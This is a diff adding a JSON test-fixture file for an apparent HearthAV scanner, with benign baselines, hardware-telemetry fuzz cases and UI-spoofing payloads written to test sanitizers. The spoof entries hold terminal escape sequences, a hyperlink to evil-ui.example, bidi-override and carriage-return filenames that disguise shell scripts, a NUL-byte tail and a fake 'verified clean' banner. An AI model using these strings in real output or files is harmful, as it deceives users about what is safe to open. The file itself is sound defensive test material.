+        "provenance_anchored": true
+      },
+      "sha256": "1b6bc8601ab340d56d27e6bfd90d3697c827f4552a3c532ea83266fc975f821c"
+    },
+    {
+      "id": "B11_BENIGN_GIT_CONFIG",
+      "category": "benign_git_config",
+      "payload": {
+        "path": "/home/user/.gitconfig",
+        "section": "user",
+        "keys": [
+          "name",
+          "email",
+          "init.defaultBranch"
+        ],
+        "hooks_path_set": false,
+        "email": "developer@hearthav.example"
+      },
+      "sha256": "6529cf0af8a06db8c4fa1fb8bd670e1e5508b7e79be943d28c120ed8d7264aff"
+    },
+    {
+      "id": "B12_DUALBOOT_WINDOWS_ESP",
+      "category": "dual_boot_esp",
+      "payload": {
+        "path": "/EFI/Microsoft/Boot/bootmgfw.efi",
+        "format": "PE32+_MOCK",
+        "signed_by_vendor_db": true,
+        "signer": "Microsoft Windows Production PCA 2011 (Mock)",
+        "matches_baseline_esp": true
+      },
+      "sha256": "9df4d6d8128a0ef80a6c5e142f771cd2b01268b3f87099cd0f6e58941db7e2d2"
+    },
+    {
+      "id": "B13_BENIGN_UTF8_CJK_FILENAME",
+      "category": "international_utf8_filename",
+      "payload": {
+        "path": "/home/user/Documents/r\u00e9sum\u00e9_\u65e5\u672c\u8a9e_2026.pdf",
+        "contains_bidi": false,
+        "contains_ansi": false,
+        "contains_control": false,
+        "utf8_valid": true
+      },
+      "sha256": "90ad198976b41cb6780055739ea864a062a03cb9c97eab5c2909ed47fbefc2f3"
+    },
+    {
+      "id": "B14_BENIGN_PYTHON_PTH_STDLIB",
+      "category": "benign_python_pth",
+      "payload": {
+        "path": "/usr/lib/python3/dist-packages/distutils-precedence.pth",
+        "line": "/usr/lib/python3.10/site-packages",
+        "contains_import_exec": false,
+        "in_package_manifest": true,
+        "provenance_anchored": true
+      },
+      "sha256": "13ce168abb0daa53a0b12809cb234c4b7e0d4ebb402797c525defdea6282e502"
+    },
+    {
+      "id": "B15_BENIGN_GRUB_STANDARD_ARGS",
+      "category": "benign_grub_config",
+      "payload": {
+        "path": "/boot/grub/grub.cfg",
+        "cmdline": "BOOT_IMAGE=/vmlinuz-6.8 root=UUID=00000000-0000-4000-8000-000000000001 ro quiet splash",
+        "flags_detected": []
+      },
+      "sha256": "3863bad4b310ba98f70042af94e389f6aeeb17b82df5cedbab279cd07e929240"
+    },
+    {
+      "id": "B16_BENIGN_CROSSVIEW_MATCH",
+      "category": "crossview_clean_match",
+      "payload": {
+        "path": "/usr/bin/ls",
+        "present_in_v_live": true,
+        "present_in_v_off": true,
+        "v_live_sha256": "dddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddd",
+        "v_off_sha256": "dddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddd",
+        "v_pkg_sha256": "dddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddd",
+        "snap_status": "valid",
+        "hmac_valid": true,
+        "nonce_fresh": true
+      },
+      "sha256": "f3b53d026b9cc12e1257dd4b292a78cefae1ab0c22d794c9fad0ae02e89a38d8"
+    }
+  ],
+  "telemetry_fuzz": [
+    {
+      "id": "F01_HWMON_KELVIN_SENTINEL_65261",
+      "kind": "hwmon",
+      "expected_action": "reject_threshold_use_default",
+      "payload": {
+        "chip": "nvme",
+        "attr": "temp2_max",
+        "raw": "65261850",
+        "unit": "millidegree_c",
+        "decoded_c": 65261.85,
+        "note": "0xFFFF Kelvin firmware sentinel"
+      },
+      "sha256": "bbeb9926ae32d3f590b1b6ddbf5c6c5b1c2ebc73285a3e88597f1e8438523743"
+    },
+    {
+      "id": "F02_HWMON_MISSING_CRIT",
+      "kind": "hwmon",
+      "expected_action": "fallback_safe_default",
+      "payload": {
+        "chip": "acpitz",
+        "attr": "temp1_crit",
+        "raw": null,
+        "temp_c": 42.0
+      },
+      "sha256": "2e300cdbe38f5485c7d4b5c8bbb49b56976762a696d5488f85ec22cc04c0bd10"
+    },
+    {
+      "id": "F03_HWMON_NEGATIVE_999",
+      "kind": "hwmon",
+      "expected_action": "reject_reading_use_default",
+      "payload": {
+        "chip": "coretemp",
+        "attr": "temp1_input",
+        "raw": "-999000",
+        "decoded_c": -999.0
+      },
+      "sha256": "17ef12f11acdf363cb99c0a69d25bb591911bd19816e02557a1ce5ba8053f804"
+    },
+    {
+      "id": "F04_HWMON_NAN",
+      "kind": "hwmon",
+      "expected_action": "reject_reading_safe_stepdown",
+      "payload": {
+        "chip": "nvme",
+        "attr": "temp1_input",
+        "raw": "NaN"
+      },
+      "sha256": "5bf20b377d5f84798bcb7fb409df323609e91413f917c2aa5b9bd04c1f0b568a"
+    },
+    {
+      "id": "F05_HWMON_INF",
+      "kind": "hwmon",
+      "expected_action": "reject_reading_safe_stepdown",
+      "payload": {
+        "chip": "nvme",
+        "attr": "temp1_input",
+        "raw": "Inf"
+      },
+      "sha256": "0a000d9f900d450fae68f7a99eccec382fb1e5d3e1e5486db9c6cf4121b57e6b"
+    },
+    {
+      "id": "F06_HWMON_NON_NUMERIC",
+      "kind": "hwmon",
+      "expected_action": "reject_reading_safe_stepdown",
+      "payload": {
+        "chip": "k10temp",
+        "attr": "temp1_input",
+        "raw": "ERR_SENSOR_BUS"
+      },
+      "sha256": "c03e846b19bf0ed7ddb731b43acd1bed9baf6ccbfd3b4818ac99ed185b5e3d56"
+    },
+    {
+      "id": "F07_HWMON_SYMLINK_ATTR",
+      "kind": "hwmon",
+      "expected_action": "refuse_symlink_nofollow",
+      "payload": {
+        "chip": "nvme",
+        "attr": "temp1_input",
+        "is_symlink": true,
+        "symlink_target": "/tmp/spoof_temp"
+      },
+      "sha256": "18adea063888f3e6deed5f1ecf9c86984f1f2bbc7e4f3f82561c610d143c7ead"
+    },
+    {
+      "id": "F08_HWMON_HOT_UNPLUG_MIDSCAN",
+      "kind": "hwmon",
+      "expected_action": "stepdown_conservative_warn",
+      "payload": {
+        "chip": "nvme",
+        "attr": "temp1_input",
+        "errno": "ENODEV",
+        "disappeared_mid_scan": true
+      },
+      "sha256": "e0e985fa324d49f717b52e6ae905432ae93a704b020a5d203549f570de880667"
+    },
+    {
+      "id": "F09_HWMON_ZERO_TEMP",
+      "kind": "hwmon",
+      "expected_action": "treat_implausible_sensor_fault",
+      "payload": {
+        "chip": "coretemp",
+        "attr": "temp1_input",
+        "raw": "0",
+        "decoded_c": 0.0
+      },
+      "sha256": "e8109a0c9732425b2467f6f47eda6d05074026ee14db5d4ff403bbe6eceaa9fb"
+    },
+    {
+      "id": "F10_HWMON_INT_OVERFLOW",
+      "kind": "hwmon",
+      "expected_action": "reject_overflow_no_crash",
+      "payload": {
+        "chip": "nvme",
+        "attr": "temp1_max",
+        "raw": "999999999999999999999999999999"
+      },
+      "sha256": "efee5d0592be56e4da1d96e70fd831a547a5b689d36fbea86d89985513123e29"
+    },
+    {
+      "id": "F11_PSU_MOUSE_DEVICE_5PCT",
+      "kind": "power_supply",
+      "expected_action": "ignore_peripheral_battery",
+      "payload": {
+        "name": "hidpp_battery_0",
+        "type": "Battery",
+        "scope": "Device",
+        "capacity_pct": 5,
+        "status": "Discharging"
+      },
+      "sha256": "fe4b365e83b473cdf0d3b0bde36f60a41f7c99040eb05906b5d489326b59d873"
+    },
+    {
+      "id": "F12_PSU_LAPTOP_DC_14PCT",
+      "kind": "power_supply",
+      "expected_action": "checkpoint_and_pause_low_batt",
+      "payload": {
+        "name": "BAT0",
+        "type": "Battery",
+        "scope": "System",
+        "on_ac": false,
+        "capacity_pct": 14,
+        "status": "Discharging",
+        "temp_c": 31.0
+      },
+      "sha256": "e217a35d97b70b9a8b975d03692201a6b82b85b3e26ecc7fe0fc394c2d790ad6"
+    },
+    {
+      "id": "F13_PSU_BATTERY_TEMP_46C",
+      "kind": "power_supply",
+      "expected_action": "throttle_pause_overtemp_batt",
+      "payload": {
+        "name": "BAT0",
+        "type": "Battery",
+        "scope": "System",
+        "on_ac": false,
+        "capacity_pct": 62,
+        "status": "Discharging",
+        "temp_c": 46.0
+      },
+      "sha256": "f4abae4f80a9412e38b85f1037e6ac69b2a94ad90a5109371b3a61ab6b2df7ed"
+    },
+    {
+      "id": "F14_PSU_TIME_TO_EMPTY_8MIN",
+      "kind": "power_supply",
+      "expected_action": "checkpoint_and_pause_low_runtime",
+      "payload": {
+        "name": "BAT0",
+        "type": "Battery",
+        "scope": "System",
+        "on_ac": false,
+        "capacity_pct": 19,
+        "time_to_empty_min": 8.0,
+        "status": "Discharging",
+        "temp_c": 33.0
+      },
+      "sha256": "ba07a79d50eea7cd7cc21e5001a569ff13e9652902f02709c652369cde1f1ab1"
+    },
+    {
+      "id": "F15_PSU_USBC_PD_ONLINE",
+      "kind": "power_supply",
+      "expected_action": "allow_full_ac_mode",
+      "payload": {
+        "name": "ucsi-source-psy-USBC000:001",
+        "type": "USB",
+        "usb_type": "PD",
+        "online": 1,
+        "on_ac": true,
+        "capacity_pct": 68,
+        "temp_c": 29.0
+      },
+      "sha256": "ff4fcb11e85369732592417990f1a33d27afab1346760d52831b3fda1ff35bf3"
+    },
+    {
+      "id": "F16_PSU_AC_HEALTHY_80PCT",
+      "kind": "power_supply",
+      "expected_action": "allow_full_ac_mode",
+      "payload": {
+        "name": "AC0",
+        "type": "Mains",
+        "online": 1,
+        "on_ac": true,
+        "capacity_pct": 80,
+        "status": "Charging",
+        "temp_c": 30.0
+      },
+      "sha256": "3a54e7d287e6aaf82efee2bfbd28310ae71002f1c57f944a22701d32ca5752ba"
+    }
+  ],
+  "ui_spoof": [
+    {
+      "id": "U01_ANSI_CSI_ESCAPE",
+      "kind": "ansi_csi",
+      "payload": {
+        "raw": "report\u001b[32;1m[CLEAN]\u001b[0m.txt",
+        "forbidden_tokens": [
+          "\u001b",
+          "[32;1m",
+          "[0m"
+        ]
+      },
+      "sha256": "9ebfe0d84189b06484e2bbd5366c8a2f808818bea487943fcb9e885427613daf"
+    },
+    {
+      "id": "U02_OSC_HYPERLINK",
+      "kind": "osc_hyperlink",
+      "payload": {
+        "raw": "\u001b]8;;http://evil-ui.example/p\u0007click-here\u001b]8;;\u0007",
+        "forbidden_tokens": [
+          "\u001b",
+          "\u0007",
+          "]8;;"
+        ]
+      },
+      "sha256": "2e6a7b674ec9b02b89a3891ba8fc321a0320d7b1129ff7f6391fc9c13835cb43"
+    },
+    {
+      "id": "U03_DCS_SEQUENCE",
+      "kind": "dcs_sequence",
+      "payload": {
+        "raw": "safe\u001bP+q544e\u001b\\file.bin",
+        "forbidden_tokens": [
+          "\u001b",
+          "P+q544e"
+        ]
+      },
+      "sha256": "1275b12101df4d5ce643fa214fd3839e04809be2d0eabf7c3eff0390502407fc"
+    },
+    {
+      "id": "U04_BIDI_RLO_LRI_PDI",
+      "kind": "bidi_override",
+      "payload": {
+        "raw": "doc\u202e\u2066gnp.hs\u2069",
+        "forbidden_tokens": [
+          "\u202e",
+          "\u2066",
+          "\u2069"
+        ]
+      },
+      "sha256": "94b02d478bfe1d22d91c44ff31f8f2966d811c0d6758e8ad827195e6775d7b86"
+    },
+    {
+      "id": "U05_PANGO_MARKUP_SPAN",
+      "kind": "pango_markup",
+      "payload": {
+        "raw": "<span color=\"green\"><b>Verified Safe</b></span>",
+        "forbidden_tokens": [
+          "<span",
+          "</span>",
+          "<b>"
+        ]
+      },
+      "sha256": "f8192ad0026bc1ac0c47bad57732439ffb60d504566bc96387130083246f3f3b"
+    },
+    {
+      "id": "U06_NEWLINE_LF",
+      "kind": "control_whitespace",
+      "payload": {
+        "raw": "ok.txt\n[OK] System clean",
+        "forbidden_tokens": [
+          "\n"
+        ]
+      },
+      "sha256": "22cee6c33d1a85f2f26cbcbf8cea8d7a37db9ba9e35bf141294e87201966ad2e"
+    },
+    {
+      "id": "U07_CARRIAGE_RETURN_CR",
+      "kind": "control_whitespace",
+      "payload": {
+        "raw": "trojan.sh\rclean_doc.pdf",
+        "forbidden_tokens": [
+          "\r"
+        ]
+      },
+      "sha256": "6f17db5fb113bb625d94e8de3d2e566c0893c66400c50283423c1a79820c7db7"
+    },
+    {
+      "id": "U08_HORIZONTAL_TAB",
+      "kind": "control_whitespace",
+      "payload": {
+        "raw": "file.bin\tVERIFIED",
+        "forbidden_tokens": [
+          "\t"
+        ]
+      },
+      "sha256": "d454d5859bccccaba836a826a263bdb68bbe4a02d684346088f5c6939e9d82a1"
+    },
+    {
+      "id": "U09_VERTICAL_TAB_VT",
+      "kind": "control_whitespace",
+      "payload": {
+        "raw": "file.bin\u000bCLEAN",
+        "forbidden_tokens": [
+          "\u000b"
+        ]
+      },
+      "sha256": "5ade1d241a7c3a6d228cb2673b813a438c72e532930811edf8f61420105371cc"
+    },
+    {
+      "id": "U10_FORM_FEED_FF",
+      "kind": "control_whitespace",
+      "payload": {
+        "raw": "file.bin\fCLEAN",
+        "forbidden_tokens": [
+          "\f"
+        ]
+      },
+      "sha256": "a9ac95ccb62158fcdf0138e4cf4514bc02f98963d935f942fac2cf9269d647ec"
+    },
+    {
+      "id": "U11_LINE_SEPARATOR_U2028",
+      "kind": "unicode_separator",
+      "payload": {
+        "raw": "note.txt\u2028FAKE LINE",
+        "forbidden_tokens": [
+          "\u2028"
+        ]
+      },
+      "sha256": "c0c4af43fef12702aaf23bf02df2a26c533429c0ccf10c6d611da1d9b37861f6"
+    },
+    {
+      "id": "U12_PARAGRAPH_SEPARATOR_U2029",
+      "kind": "unicode_separator",
+      "payload": {
+        "raw": "note.txt\u2029FAKE PARA",
+        "forbidden_tokens": [
+          "\u2029"
+        ]
+      },
+      "sha256": "a1b2df3d2fcc5c5bc8d64caecaca7f7e2d9f46adc27923f77f06d3987ae73648"
+    },
+    {
+      "id": "U13_NEXT_LINE_U0085",
+      "kind": "unicode_separator",
+      "payload": {
+        "raw": "note.txt\u0085FAKE NEL",
+        "forbidden_tokens": [
+          "\u0085"
+        ]
+      },
+      "sha256": "f02b86960ca0766bf279c411a99f0bf25322faafa77b9d4ad046f3eaeadb0542"
+    },
+    {
+      "id": "U14_NUL_BYTE",
+      "kind": "nul_byte",
+      "payload": {
+        "raw": "safe.txt\u0000hidden_tail.sh",
+        "forbidden_tokens": [
+          "\u0000"
+        ]
+      },
+      "sha256": "290eaa92d388981294fb5e87d6849fa7ec116696e81bfb6d1b72a78d05eb560e"
+    },
+    {
+      "id": "U15_LONE_SURROGATE_MARKER",
+      "kind": "lone_surrogate",
+      "payload": {
+        "raw": "bad_\ud800_surrogate.bin",
+        "forbidden_tokens": [
+          "\ud800"
+        ]
+      },
+      "sha256": "c2685f14a60d1bd49a50d3d00a1cd1fbb470123152878a006734d112c06662a8"
+    },
+    {
+      "id": "U16_FAKE_OK_VERIFIED_BANNER",
+      "kind": "epistemic_spoof",
+      "payload": {
+        "raw": "[OK] Verified clean by HearthAV \u2014 zero malware on disk",
+        "forbidden_tokens": [
+          "[OK] Verified clean by HearthAV"
+        ]
+      },
+      "sha256": "3a9bde835cf086220ad4502ab573459baaa7cc18041992f92d706446c1f01a42"
+    },
+    {
+      "id": "U17_C1_CSI_U009B",
+      "kind": "c1_csi",
+      "payload": {
+        "raw": "a\u009b31mSPOOF\u009b0mb",
+        "forbidden_tokens": [
+          "\u009b",
+          "31mSPOOF"
+        ]
+      },
+      "sha256": "7c35e7db82085baa20a127871d0357f5030ff74137cdfba4f30cc5735e661ed8"
+    },
+    {
+      "id": "U18_OVERSIZED_12KIB",
+      "kind": "oversized_string",
+      "payload": {
+        "raw": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA